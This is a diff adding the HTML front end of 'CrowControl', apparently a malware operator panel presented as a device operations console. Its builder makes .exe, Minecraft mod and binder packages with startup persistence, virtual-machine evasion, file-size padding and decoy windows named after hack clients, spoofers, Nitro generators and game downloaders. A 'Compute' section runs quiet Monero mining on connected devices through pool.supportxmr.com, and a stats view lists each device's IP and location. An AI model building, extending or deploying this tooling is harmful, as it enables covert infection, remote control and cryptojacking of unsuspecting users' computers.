@@ -1,0 +1,2221 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="theme-color" content="#060606" />
+  <title>CrowControl — Device Operations Console</title>
+  <link rel="icon" type="image/png" href="logo.png">
+  <meta name="description" content="Device operations, monitoring and support dashboard." />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="style.css?v=20260905_v5" />
+  <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css" />
+  <link rel="stylesheet" href="theme.css?v=20261220_ck2" />
+  <link rel="stylesheet" href="xmas.css?v=20261223_6" />
+  <link rel="stylesheet" href="sale.css?v=20261223_1" />
+  <script src="https://unpkg.com/leaflet@1.9.4/dist/leaflet.js"></script>
+  <script>
+    // Static UI preview ? no sign-in or network connection required.
+  </script>
+</head>
+<body>
+
+<div class="app">
+  <!-- ── Sidebar ──────────────────────────────────────────────────────────── -->
+  <aside class="sidebar" id="sidebar">
+    <div class="sidebar-logo">
+      <span class="brand-mark" aria-hidden="true"></span>
+      <span class="logo-text">Crow Control</span>
+      <span class="logo-sub">Console</span>
+    </div>
+
+    <nav class="sidebar-nav">
+      <div class="nav-label">Workspace</div>
+      <button class="nav-item active" id="nav-dashboard" onclick="App.showView('dashboard')">
+        <span class="nav-index">01</span><span class="nav-text">Dashboard</span>
+      </button>
+      <button class="nav-item" id="nav-devices" onclick="App.showView('devices')">
+        <span class="nav-index">02</span><span class="nav-text">Devices</span>
+      </button>
+      <button class="nav-item" id="nav-builder" onclick="App.showView('builder')">
+        <span class="nav-index">03</span><span class="nav-text">Connector Setup</span>
+      </button>
+      <button class="nav-item" id="nav-stats" onclick="App.showView('stats')">
+        <span class="nav-index">04</span><span class="nav-text">Usage</span>
+      </button>
+      <button class="nav-item" id="nav-miner" onclick="App.showView('miner')">
+        <span class="nav-index">05</span><span class="nav-text">Compute</span><span class="nav-count" id="miner-count-badge"></span><span class="nav-tag">PRO</span>
+      </button>
+
+      <div class="nav-divider"></div>
+      <div class="nav-label">Account</div>
+      <button class="nav-item" id="nav-settings" onclick="App.showView('settings')">
+        <span class="nav-index">06</span><span class="nav-text">Settings</span>
+      </button>
+      <button class="nav-item" id="nav-features" onclick="App.showView('features')">
+        <span class="nav-index">07</span><span class="nav-text">Features</span>
+      </button>
+      <button class="nav-item" id="nav-pricing" onclick="App.showView('pricing')">
+        <span class="nav-index">08</span><span class="nav-text">Pricing</span>
+      </button>
+
+      <div class="nav-divider"></div>
+      <div class="nav-label">Workspace Tools</div>
+      <button class="nav-item" id="nav-extra" onclick="App.showView('extra')">
+        <span class="nav-index">09</span><span class="nav-text">Notifications</span>
+      </button>
+
+      <div class="nav-divider"></div>
+      <a class="nav-item nav-discord" href="https://discord.gg/9NZASrBwra" target="_blank" rel="noopener">
+        <span class="nav-index">--</span><span class="nav-text">Discord Server</span>
+      </a>
+    </nav>
+
+    <div class="sidebar-footer">
+      <div class="connection-status" id="conn-status">
+        <span class="status-dot" id="status-dot"></span>
+        <span id="status-label">Connecting…</span>
+      </div>
+    </div>
+  </aside>
+
+  <!-- ── Main ─────────────────────────────────────────────────────────────── -->
+  <main class="main" id="main">
+    <header class="topbar">
+      <div class="topbar-left">
+        <h1 id="page-title">Dashboard</h1>
+        <span class="device-count-badge" id="device-count-badge">0 devices</span>
+      </div>
+      <div class="topbar-right">
+        <a class="top-link" href="https://discord.gg/9NZASrBwra" target="_blank" rel="noopener">Discord</a>
+        <button id="cc-bug-btn" class="top-btn" onclick="App.showBugModal()">
+          <span>Feedback</span>
+          <span id="cc-bug-unread-dot" class="unread-dot" style="display:none"></span>
+        </button>
+        <button class="top-btn" title="Refresh device list" onclick="App.refreshDevices()">Refresh</button>
+        <span id="cc-plan-badge" class="plan-badge" style="display:none">FREE</span>
+        <button id="cc-upgrade-btn" class="top-btn top-btn-accent" onclick="App.showUpgradeModal()" style="display:none">Upgrade to Pro</button>
+        <span id="cc-username" class="top-user"></span>
+        <button class="top-btn" onclick="App.logout()">Sign Out</button>
+      </div>
+    </header>
+
+    <!-- ── Dashboard ─────────────────────────────────────────────────────── -->
+    <section class="view active" id="view-dashboard">
+      <div class="dashboard-hub" id="dashboard-hub">
+        <div class="hub-map-card">
+          <div class="hub-map-header">
+            <div class="hub-map-title">
+              <span class="hub-live-dot"></span>
+              <span>Workspace Network</span>
+              <span class="hub-map-sub">Live map</span>
+            </div>
+            <div class="hub-map-stats">
+              <span class="hub-tag"><b id="hub-online-count">0</b> Online</span>
+              <span class="hub-tag"><b id="hub-total-count">0</b> Total</span>
+            </div>
+          </div>
+          <div class="hub-map-canvas-wrap">
+            <div id="real-world-map"></div>
+          </div>
+        </div>
+
+        <aside class="hub-side-card">
+          <div class="hub-side-header">
+            <h3>Operations &amp; Locations</h3>
+            <span class="hub-status-pill">Active Devices</span>
+          </div>
+
+          <div class="hub-metrics">
+            <div class="hub-metric-box">
+              <div class="metric-val" id="metric-online">0</div>
+              <div class="metric-lbl">Active Sessions</div>
+            </div>
+            <div class="hub-metric-box">
+              <div class="metric-val" id="metric-total">0</div>
+              <div class="metric-lbl">Total Devices</div>
+            </div>
+          </div>
+
+          <div class="hub-geo">
+            <div class="hub-geo-head"><span>Top Countries</span><span>Active</span></div>
+            <div id="hub-countries-list">
+              <div class="hub-empty-line">No active sessions</div>
+            </div>
+          </div>
+
+          <div class="hub-quota-card" id="hub-quota-card">
+            <div class="quota-header">
+              <span id="quota-title">Device Quota</span>
+              <span id="quota-val">0 / 5 Used</span>
+            </div>
+            <div class="quota-bar-bg">
+              <div class="quota-bar-fill" id="quota-bar-fill" style="width: 0%;"></div>
+            </div>
+            <p id="quota-desc">Free tier allows up to 5 managed devices.</p>
+          </div>
+
+          <div class="hub-quick-actions">
+            <button class="btn btn-primary" onclick="App.showView('devices')">Manage devices</button>
+            <button class="btn btn-ghost" onclick="App.showView('builder')">Connect device</button>
+          </div>
+        </aside>
+      </div>
+
+      <div class="empty-state" id="empty-state">
+        <div class="empty-label">Standby</div>
+        <h2>No devices yet</h2>
+        <p>Run <code>connector.exe</code> on a device to see it appear here.</p>
+      </div>
+      <div class="device-grid" id="device-grid"></div>
+    </section>
+
+    <!-- ── Devices ───────────────────────────────────────────────────────── -->
+    <section class="view" id="view-devices">
+      <div class="page-head">
+        <div>
+          <div class="eyebrow">Workspace / Devices</div>
+          <h2>Managed Devices</h2>
+        </div>
+        <button class="btn btn-danger" onclick="App.clearAllGhostDevices()">Clear offline devices</button>
+      </div>
+      <div class="devices-table-wrap">
+        <table class="devices-table" id="devices-table">
+          <thead>
+            <tr>
+              <th>Hostname</th><th>OS</th><th>Resolution</th>
+              <th>FPS</th><th>Last Seen</th><th>Startup</th>
+              <th>Status</th><th>Action</th>
+            </tr>
+          </thead>
+          <tbody id="devices-tbody"></tbody>
+        </table>
+      </div>
+    </section>
+
+    <!-- ── Builder ───────────────────────────────────────────────────────── -->
+    <section class="view" id="view-builder">
+      <div class="builder-inner">
+        <div class="page-head">
+          <div>
+            <div class="eyebrow">Connector / Setup</div>
+            <h2>Create Connector</h2>
+            <p>Choose a package type and create it. Account: <strong id="ab-user-account">...</strong></p>
+          </div>
+          <span id="ab-cooldown-badge" class="tag tag-red" style="display:none;">Cooldown</span>
+        </div>
+
+        <div class="builder-tabs">
+          <button id="ab-tab-exe" class="tab active" onclick="App.switchBuilderTab('exe')">
+            <span class="tab-num">01</span><span>Windows (.exe)</span>
+          </button>
+          <button id="ab-tab-jar" class="tab" onclick="App.switchBuilderTab('jar')">
+            <span class="tab-num">02</span><span>Mod package (.jar)</span><span class="tag">PRO</span>
+          </button>
+          <button id="ab-tab-binder" class="tab" onclick="App.switchBuilderTab('binder')">
+            <span class="tab-num">03</span><span>Package bundle</span><span class="tag">PRO</span>
+          </button>
+        </div>
+
+        <!-- TAB 1: Windows Node Package -->
+        <div id="ab-panel-exe" class="builder-panel" style="display:flex;">
+          <div class="builder-card">
+            <div class="builder-card-title"><span>01 / Basic Configuration</span></div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-name">Package name</label>
+              <div class="builder-control">
+                <input id="ab-name" type="text" value="CrowControl" placeholder="CrowControl" class="builder-input" />
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-icon-input">Icon (ICO/PNG)</label>
+              <div class="builder-control">
+                <div class="file-line">
+                  <label for="ab-icon-input" class="btn btn-file">Choose file</label>
+                  <input id="ab-icon-input" type="file" accept=".ico,.png,.jpg,.jpeg" class="hidden-input" onchange="App.abIconChange(this)" />
+                  <span id="ab-icon-name" class="file-name">No file chosen</span>
+                </div>
+                <img id="ab-icon-preview" src="" alt="" class="icon-preview" style="display:none;" />
+              </div>
+            </div>
+          </div>
+
+          <div class="builder-card">
+            <div class="builder-card-title"><span>02 / Startup</span></div>
+            <div class="builder-row">
+              <label class="builder-lbl">Startup</label>
+              <div class="builder-control check-line">
+                <label class="check-label">
+                  <input type="checkbox" id="ab-enable-startup" />
+                  <span>Launch automatically after install</span>
+                </label>
+                <span class="hint">Adds the package to startup after installation.</span>
+              </div>
+            </div>
+          </div>
+
+          <div class="builder-card card-alert">
+            <div class="builder-card-title"><span>03 / Compatibility</span></div>
+            <div class="builder-row">
+              <label class="builder-lbl">Environment check</label>
+              <div class="builder-control">
+                <div class="check-line">
+                  <label class="check-label">
+                    <input type="checkbox" id="ab-anti-vm" />
+                    <span>Skip virtual environments</span>
+                  </label>
+                  <span class="tag tag-red">Experimental</span>
+                </div>
+                <span class="hint">Skips virtual machines and test environments automatically. <strong class="warn-text">May have false positives on low-spec computers.</strong></span>
+              </div>
+            </div>
+          </div>
+
+          <div class="builder-card">
+            <div class="builder-card-title">
+              <span>04 / File Size</span>
+              <span class="tag">PRO ONLY</span>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl">Adjust file size</label>
+              <div class="builder-control">
+                <label class="check-label">
+                  <input type="checkbox" id="ab-enable-puffer" onchange="var r=document.getElementById('ab-puffer-row');if(r)r.style.opacity=this.checked?'1':'0.5';if(window.App&&App.abTogglePufferSlider)App.abTogglePufferSlider();" />
+                  <span>Custom file size</span>
+                </label>
+              </div>
+            </div>
+            <div class="builder-row puffer-row" id="ab-puffer-row">
+              <label class="builder-lbl" for="ab-puffer-size">File size</label>
+              <div class="builder-control range-line">
+                <input type="range" id="ab-puffer-size" min="75" max="750" step="5" value="75" oninput="var v=this.value+' MB';document.getElementById('ab-puffer-val').textContent=v;var c=document.getElementById('ab-enable-puffer');if(c&&!c.checked){c.checked=true;var r=document.getElementById('ab-puffer-row');if(r)r.style.opacity='1';}if(window.App&&App.abUpdatePufferVal)App.abUpdatePufferVal(this.value);" />
+                <span id="ab-puffer-val">75 MB</span>
+              </div>
+            </div>
+            <div class="builder-note">Adds padding to the package file size on disk (75 MB to 750 MB). Useful when a package needs a larger footprint.</div>
+          </div>
+
+          <div class="builder-card">
+            <div class="builder-card-title"><span>05 / Startup Window</span></div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-preset">Preset</label>
+              <div class="builder-control">
+                <select id="ab-preset" class="builder-input" onchange="App.abPresetChange()">
+                  <option value="none">None — run silently (no window)</option>
+                  <option value="hackingclient">Utility Console — demo utility window</option>
+                  <option value="spoofer">System Info — demo system panel</option>
+                  <option value="skinchanger">Theme Manager — demo appearance panel</option>
+                  <option value="skidtool">Toolkit — demo multi-tool window</option>
+                  <option value="crackedsoftware">Setup Wizard — demo installer window</option>
+                  <option value="nitrogenerator">Gift Generator — demo promo window</option>
+                  <option value="pcoptimizer">PC Cleanup — demo optimizer window</option>
+                  <option value="cryptobrute">Balance Checker — demo finance window</option>
+                  <option value="gta6downloader">Game Launcher — demo downloader window</option>
+                  <option value="minecraftmodpack">Modpack Installer — demo mod window</option>
+                </select>
+              </div>
+            </div>
+            <div id="ab-hc-config" class="builder-subconfig">
+              <div class="builder-row">
+                <label class="builder-lbl" for="ab-hc-game">Game Name</label>
+                <div class="builder-control">
+                  <input id="ab-hc-game" type="text" value="Fortnite" placeholder="e.g. Valorant" class="builder-input" oninput="App.abUpdatePreview()" />
+                </div>
+              </div>
+              <div class="builder-row">
+                <label class="builder-lbl" for="ab-hc-soft">Software Name</label>
+                <div class="builder-control">
+                  <input id="ab-hc-soft" type="text" value="Utility Pro" placeholder="e.g. Utility Pro" class="builder-input" oninput="App.abUpdatePreview()" />
+                </div>
+              </div>
+              <div class="builder-row">
+                <label class="builder-lbl">Color Theme</label>
+                <div class="builder-control" id="ab-theme-btns"></div>
+              </div>
+              <div class="builder-row">
+                <label class="builder-lbl">Preview</label>
+                <div class="builder-control">
+                  <div id="ab-preview-box">
+                    <div id="ab-pvw-border1">  ╔══════════════════════════════════╗</div>
+                    <div id="ab-pvw-name">  ║         Utility Pro               ║</div>
+                    <div id="ab-pvw-game">  ║         for Windows             ║</div>
+                    <div id="ab-pvw-border2">  ╚══════════════════════════════════╝</div>
+                    <div id="ab-pvw-init">  Initializing... <span id="ab-pvw-ok">OK</span></div>
+                    <div id="ab-pvw-menu">  ┌─ 1.Start  2.Settings  3.Update  4.Exit ─┐</div>
+                  </div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="builder-actions">
+            <button class="btn btn-primary" id="ab-build-btn" onclick="App.abBuild()">Create package</button>
+            <button class="btn btn-ghost" id="ab-dl-btn" onclick="App.abDownload()" style="display:none;">Download</button>
+          </div>
+          <div id="ab-status" class="builder-status" style="display:none;">
+            <span id="ab-status-text">Creating package...</span>
+          </div>
+        </div>
+
+        <!-- TAB 2: Mod Package (.jar) Builder -->
+        <div id="ab-panel-jar" class="builder-panel" style="display:none;">
+          <div class="notice">
+            <strong>Add-on — Optional Feature</strong>
+            <span>The Minecraft Mod builder is currently in beta. Builds may fail or produce unstable results. Use at your own risk and report any issues on our Discord.</span>
+          </div>
+          <div class="builder-card">
+            <div class="builder-card-title">
+              <span>Mod Package Configuration</span>
+              <span class="tag">PRO ONLY</span>
+            </div>
+            <div class="builder-copy">
+              Creates a clean <strong>Fabric mod (.jar)</strong> that users place inside their <code>.minecraft/mods/</code> folder. When Minecraft starts with Fabric Loader, it connects to your workspace automatically.
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-jar-name">Mod package name</label>
+              <div class="builder-control">
+                <input id="ab-jar-name" type="text" value="FPSBooster" placeholder="FPSBooster" class="builder-input" />
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl">Mod file size</label>
+              <div class="builder-control">
+                <label class="check-label">
+                  <input type="checkbox" id="ab-jar-enable-puffer" onchange="App.abJarTogglePufferSlider()" />
+                  <span>Adjust .jar file size</span>
+                </label>
+                <span class="hint">Adds an internal cache asset so the final .jar reaches the selected size. Maximum 10 MB.</span>
+              </div>
+            </div>
+            <div class="builder-row puffer-row" id="ab-jar-puffer-row" style="opacity:0.5;">
+              <label class="builder-lbl" for="ab-jar-puffer-size">File size</label>
+              <div class="builder-control range-line">
+                <input type="range" id="ab-jar-puffer-size" min="1" max="10" step="1" value="5" oninput="App.abJarUpdatePufferVal(this.value)" />
+                <span id="ab-jar-puffer-val">5 MB</span>
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-jar-sideload-input">Mod bundle <span class="tag" style="margin-left:6px">PRO</span></label>
+              <div class="builder-control">
+                <div style="display:flex;align-items:center;gap:10px;flex-wrap:wrap">
+                  <button type="button" class="btn btn-file" onclick="document.getElementById('ab-jar-sideload-input').click()">Select .jar</button>
+                  <span id="ab-jar-sideload-name" class="file-name">No file chosen (optional · Max 35 MB)</span>
+                  <button type="button" class="btn btn-ghost" id="ab-jar-sideload-clear" style="display:none;padding:6px 10px;font-size:12px" onclick="App.abJarSideloadClear()">Remove</button>
+                </div>
+                <input id="ab-jar-sideload-input" type="file" accept=".jar,application/java-archive" class="hidden-input" onclick="this.value=null" onchange="App.abJarSideloadChange(this)" />
+                <span class="hint">Optional second .jar bundled inside the mod. When Minecraft launches on the device, it is extracted to a temporary folder and loaded alongside the mod.</span>
+              </div>
+            </div>
+            <div class="builder-actions builder-actions-padded">
+              <button class="btn btn-primary" id="ab-jar-build-btn" onclick="App.abBuildJar()">Create .jar</button>
+              <button class="btn btn-ghost" id="ab-jar-dl-btn" onclick="App.abDownloadJar()" style="display:none;">Download .jar</button>
+            </div>
+            <div id="ab-jar-status" class="builder-status builder-status-padded" style="display:none;">
+              <span id="ab-jar-status-text">Preparing package...</span>
+            </div>
+          </div>
+        </div>
+
+        <!-- TAB 3: Package bundle -->
+        <div id="ab-panel-binder" class="builder-panel" style="display:none;">
+          <div class="builder-card">
+            <div class="builder-card-title">
+              <span>Package bundle</span>
+              <span class="tag">PRO ONLY</span>
+            </div>
+            <div class="builder-copy">
+              Choose a program file (up to 100MB). The builder will create a package that <strong>opens it automatically after setup.</strong> when launched, so the original program opens normally while the connector starts in the background.
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-binder-name">Package name</label>
+              <div class="builder-control">
+                <input id="ab-binder-name" type="text" value="CrowControl" placeholder="CrowControl" class="builder-input" />
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl" for="ab-sideload-input">Selected program</label>
+              <div class="builder-control">
+                <div class="file-line">
+                  <button type="button" class="btn btn-file" onclick="document.getElementById('ab-sideload-input').click()">Select EXE</button>
+                  <input id="ab-sideload-input" type="file" accept=".exe" class="hidden-input" onclick="this.value=null" onchange="App.abSideloadChange(this)" />
+                  <span id="ab-sideload-name" class="file-name">No file chosen (Max 100MB)</span>
+                </div>
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl">Persistence</label>
+              <div class="builder-control">
+                <label class="check-label">
+                  <input type="checkbox" id="ab-binder-startup" checked />
+                  <span>Launch at sign-in and keep active</span>
+                </label>
+              </div>
+            </div>
+            <div class="builder-row">
+              <label class="builder-lbl">Environment check</label>
+              <div class="builder-control">
+                <label class="check-label">
+                  <input type="checkbox" id="ab-binder-antivm" />
+                  <span>Skip virtual environments (Experimental)</span>
+                </label>
+              </div>
+            </div>
+            <div class="builder-actions builder-actions-padded">
+              <button class="btn btn-primary" id="ab-binder-build-btn" onclick="App.abBuildBinder()">Create bundled package</button>
+              <button class="btn btn-ghost" id="ab-binder-dl-btn" onclick="App.abDownloadBinder()" style="display:none;">Download</button>
+            </div>
+            <div id="ab-binder-status" class="builder-status builder-status-padded" style="display:none;">
+              <span id="ab-binder-status-text">Building...</span>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Stats (connection timelines + connected devices) -->
+    <section class="view" id="view-stats">
+      <div class="stats-wrap">
+        <div class="page-head stats-head">
+          <div>
+            <div class="eyebrow">Workspace / Usage</div>
+            <h2>Usage Overview</h2>
+            <p>See how many devices were online over time. Status updates automatically.</p>
+          </div>
+          <div class="stats-head-side">
+            <span class="stats-live" id="stats-live"><i class="stats-live-dot" aria-hidden="true"></i><span id="stats-live-label">0 online now</span></span>
+            <button type="button" class="btn btn-ghost stats-refresh" id="stats-refresh-btn" onclick="App.statsRefresh()">Refresh</button>
+          </div>
+        </div>
+
+        <div class="stats-kpis" id="stats-kpis">
+          <div class="stats-kpi">
+            <div class="stats-kpi-label">Online Now</div>
+            <div class="stats-kpi-value" id="stats-online">-</div>
+            <div class="stats-kpi-sub" id="stats-online-sub">of 0 devices</div>
+          </div>
+          <div class="stats-kpi">
+            <div class="stats-kpi-label">Peak Online</div>
+            <div class="stats-kpi-value" id="stats-peak">-</div>
+            <div class="stats-kpi-sub" id="stats-peak-sub">last 24 hours</div>
+          </div>
+          <div class="stats-kpi">
+            <div class="stats-kpi-label">Average Online</div>
+            <div class="stats-kpi-value" id="stats-avg">-</div>
+            <div class="stats-kpi-sub" id="stats-avg-sub">per hour</div>
+          </div>
+          <div class="stats-kpi">
+            <div class="stats-kpi-label">Connections</div>
+            <div class="stats-kpi-value" id="stats-connections">-</div>
+            <div class="stats-kpi-sub" id="stats-connections-sub">in last 24 hours</div>
+          </div>
+        </div>
+
+        <div class="stats-card">
+          <div class="stats-card-head">
+            <div class="stats-card-title">
+              <span>Online Timeline</span>
+              <span class="stats-card-sub" id="stats-timeline-sub">Last 24 hours</span>
+            </div>
+            <div class="stats-range" role="tablist" aria-label="Timeline range">
+              <button type="button" class="stats-range-btn active" role="tab" aria-selected="true" data-range="24h" onclick="App.statsSetRange('24h')">24 Hours</button>
+              <button type="button" class="stats-range-btn" role="tab" aria-selected="false" data-range="7d" onclick="App.statsSetRange('7d')">7 Days</button>
+              <button type="button" class="stats-range-btn" role="tab" aria-selected="false" data-range="30d" onclick="App.statsSetRange('30d')">30 Days</button>
+            </div>
+          </div>
+          <div class="stats-chart-wrap">
+            <div class="stats-chart" id="stats-chart" aria-label="Devices online over time">
+              <div class="stats-yaxis" id="stats-yaxis"><span>1</span><span>0</span></div>
+              <div class="stats-plot">
+                <div class="stats-grid" aria-hidden="true"><i></i><i></i><i></i></div>
+                <div class="stats-bars" id="stats-bars"></div>
+                <div class="stats-chart-empty" id="stats-chart-empty" style="display:none;">No devices online in this period.</div>
+              </div>
+            </div>
+            <div class="stats-xaxis" id="stats-xaxis" aria-hidden="true"></div>
+          </div>
+          <div class="stats-chart-meta">
+            <span class="stats-legend"><i class="stats-swatch stats-swatch-bar"></i>Devices online in bucket</span>
+            <span class="stats-legend"><i class="stats-swatch stats-swatch-current"></i>Current bucket</span>
+            <span id="stats-generated">-</span>
+          </div>
+        </div>
+
+        <div class="stats-card">
+          <div class="stats-card-head">
+            <div class="stats-card-title">
+              <span>Managed Devices</span>
+              <span class="stats-card-sub" id="stats-devices-sub">0 devices</span>
+            </div>
+          </div>
+          <div class="stats-table-wrap">
+            <table class="stats-table" aria-label="Devices and connection history">
+              <thead>
+                <tr>
+                  <th>Device</th>
+                  <th>Status</th>
+                  <th>OS</th>
+                  <th>Location</th>
+                  <th>IP</th>
+                  <th>Last Seen</th>
+                  <th>Sessions</th>
+                  <th>Uptime</th>
+                </tr>
+              </thead>
+              <tbody id="stats-devices-body">
+                <tr><td colspan="8" class="stats-empty">Loading usage...</td></tr>
+              </tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- ── Compute Nodes ───────────────────────────────────────────────────── -->
+    <section class="view" id="view-miners">
+      <div class="miner-wrap">
+        <div class="page-head">
+          <div>
+            <div class="eyebrow">Workspace / Compute</div>
+            <h2>Compute Nodes</h2>
+            <p>Manage optional compute jobs and monitor their status.</p>
+          </div>
+          <span id="miner-online-badge" class="tag">0 nodes online</span>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <span class="panel-title">Overview</span>
+            <div class="panel-spacer"></div>
+            <input id="earnings-wallet" type="text" class="control wallet-input" placeholder="Enter XMR wallet to track earnings…" oninput="App.saveGlobalWallet(this.value)" />
+            <button onclick="App.fetchOverview()" class="btn btn-small">Refresh</button>
+          </div>
+          <div class="stat-grid">
+            <div class="stat-box">
+              <div class="stat-label">Balance</div>
+              <div id="earn-balance" class="stat-value">—</div>
+              <div class="stat-sub" id="earn-balance-usd"></div>
+            </div>
+            <div class="stat-box">
+              <div class="stat-label">Total Used</div>
+              <div id="earn-paid" class="stat-value">—</div>
+              <div class="stat-sub" id="earn-paid-usd"></div>
+            </div>
+            <div class="stat-box">
+              <div class="stat-label">Pool Rate</div>
+              <div id="earn-hr" class="stat-value">—</div>
+              <div class="stat-sub">from pool</div>
+            </div>
+            <div class="stat-box">
+              <div class="stat-label">Estimated Today</div>
+              <div id="earn-daily" class="stat-value">—</div>
+              <div class="stat-sub" id="earn-daily-usd"></div>
+            </div>
+          </div>
+          <div class="chart-wrap">
+            <div class="stat-label">Combined Rate (last 60 min)</div>
+            <canvas id="hashrate-chart" height="60"></canvas>
+          </div>
+          <div id="earnings-status" class="panel-status" style="display:none;"></div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <span class="panel-title">Global Controls</span>
+            <span class="panel-note">Affects all connected nodes</span>
+          </div>
+          <div class="panel-body">
+            <div class="form-line">
+              <label for="global-wallet">Wallet</label>
+              <input id="global-wallet" type="text" class="control" placeholder="Global XMR wallet (used for Start All)" oninput="App.saveGlobalWallet(this.value)" />
+            </div>
+            <div class="form-line">
+              <label for="global-pool">Pool</label>
+              <input id="global-pool" type="text" class="control" value="pool.supportxmr.com:3333" oninput="App.saveGlobalPool(this.value)" />
+            </div>
+            <div class="form-line">
+              <label>Power</label>
+              <div class="inline-row">
+                <button id="gpwr-low" class="chip" onclick="App.globalSetPower('low')">Low</button>
+                <button id="gpwr-mid" class="chip active" onclick="App.globalSetPower('mid')">Mid</button>
+                <button id="gpwr-high" class="chip" onclick="App.globalSetPower('high')">High</button>
+                <label class="check-label check-inline">
+                  <input type="checkbox" id="global-stealth" onchange="App.globalSetStealth(this.checked)" />
+                  <span>Quiet All</span>
+                </label>
+              </div>
+            </div>
+            <div class="miner-actions">
+              <button class="btn btn-primary" onclick="App.globalStartAll()">Start All</button>
+              <button class="btn btn-danger" onclick="App.globalStopAll()">Stop All</button>
+              <button class="btn btn-ghost" onclick="App.globalStealthAll(true)">Quiet All</button>
+              <button class="btn btn-ghost" onclick="App.globalStealthAll(false)">Quiet Off</button>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <span class="panel-title">Node Package</span>
+            <span class="panel-note">Standalone compute package with your configuration included.</span>
+          </div>
+          <div class="panel-body">
+            <div class="form-line">
+              <label for="builder-wallet">Wallet *</label>
+              <div class="field-grow">
+                <input id="builder-wallet" type="text" class="control" placeholder="Your XMR wallet address (required)" oninput="App.saveGlobalWallet(this.value); document.getElementById('builder-wallet-warn').style.display=this.value?'none':''" />
+                <div id="builder-wallet-warn" class="field-error" style="display:none;">Wallet address is required to build.</div>
+              </div>
+            </div>
+            <div class="form-line">
+              <label for="builder-pool">Pool</label>
+              <input id="builder-pool" type="text" class="control" value="pool.supportxmr.com:3333" />
+            </div>
+            <div class="form-line">
+              <label for="builder-server-url">Server URL</label>
+              <input id="builder-server-url" type="text" class="control" value="ws://localhost:3000" placeholder="ws://YOUR_IP:3000" />
+            </div>
+            <div class="form-line">
+              <label>Power</label>
+              <div class="inline-row">
+                <button id="bpwr-low" class="chip" onclick="App.builderSetPower('low')">Low</button>
+                <button id="bpwr-mid" class="chip active" onclick="App.builderSetPower('mid')">Mid</button>
+                <button id="bpwr-high" class="chip" onclick="App.builderSetPower('high')">High</button>
+                <label class="check-label check-inline">
+                  <input type="checkbox" id="builder-stealth" checked />
+                  <span>Start minimized</span>
+                </label>
+                <span class="threads-line"><label for="builder-threads">Threads</label><input id="builder-threads" type="number" value="-1" min="-1" max="128" class="control threads-input" /></span>
+              </div>
+            </div>
+            <div class="miner-actions miner-actions-right">
+              <button class="btn btn-primary" id="builder-build-btn" onclick="App.buildMinerExe()">Create package</button>
+              <a id="builder-download-btn" href="/api/download-miner" download="CrowMiner.exe" class="btn btn-ghost" style="display:none;">Download package</a>
+            </div>
+            <p class="builder-note">Requires: <code>pip install pyinstaller</code></p>
+            <div id="builder-progress-container" class="progress-wrap" style="display:none;">
+              <div class="progress-head">
+                <span id="builder-progress-text">Building...</span>
+                <span id="builder-progress-pct">0%</span>
+              </div>
+              <div class="progress-track">
+                <div id="builder-progress-bar" style="width:0%;"></div>
+              </div>
+            </div>
+            <div id="builder-log" style="display:none;">
+              <div id="builder-log-entries"></div>
+            </div>
+          </div>
+        </div>
+
+        <div id="miner-empty" class="empty-state miner-empty">
+          <div class="empty-label">No signal</div>
+          <p>No nodes connected.<br>Run <code>connector.bat</code> inside the <strong>Compute</strong> folder on a device.</p>
+        </div>
+        <div id="miner-grid" class="miner-grid"></div>
+      </div>
+    </section>
+
+    <!-- ── Settings ──────────────────────────────────────────────────────── -->
+    <section class="view" id="view-settings">
+      <div class="settings-wrap">
+        <div class="page-head">
+          <div>
+            <div class="eyebrow">Account / Security</div>
+            <h2>Change Password</h2>
+            <p>Update your account password. You must re-enter your current password.</p>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head"><span class="panel-title">Password</span></div>
+          <div class="panel-body">
+            <div class="field">
+              <label for="cp-old-pw">Current (Old) Password <span class="req">*</span></label>
+              <input type="password" id="cp-old-pw" class="control" placeholder="Enter your current password" autocomplete="current-password" />
+            </div>
+            <div class="field">
+              <label for="cp-new-pw">New Password <span class="req">*</span></label>
+              <input type="password" id="cp-new-pw" class="control" placeholder="Minimum 6 characters" autocomplete="new-password" />
+            </div>
+            <div class="field">
+              <label for="cp-confirm-pw">Confirm New Password <span class="req">*</span></label>
+              <input type="password" id="cp-confirm-pw" class="control" placeholder="Re-enter new password" autocomplete="new-password" />
+            </div>
+            <div id="cp-status" class="form-status" style="display:none;"></div>
+            <div class="form-actions">
+              <button id="cp-submit-btn" class="btn btn-primary" onclick="App.changePassword()">Save New Password</button>
+            </div>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head"><span class="panel-title">Workspace Access Key &amp; Device Access</span></div>
+          <div class="panel-body">
+            <p class="panel-copy">This access key links connector packages to your workspace. Resetting it disconnects existing devices and retires old packages.</p>
+            <div class="field">
+              <label for="settings-agent-token">Workspace Access Key</label>
+              <div class="token-row">
+                <input type="text" id="settings-agent-token" class="control token-input" readonly value="" />
+                <button type="button" id="btn-reset-agent-token" class="btn btn-danger" onclick="App.resetAgentToken()">Reset Key</button>
+              </div>
+            </div>
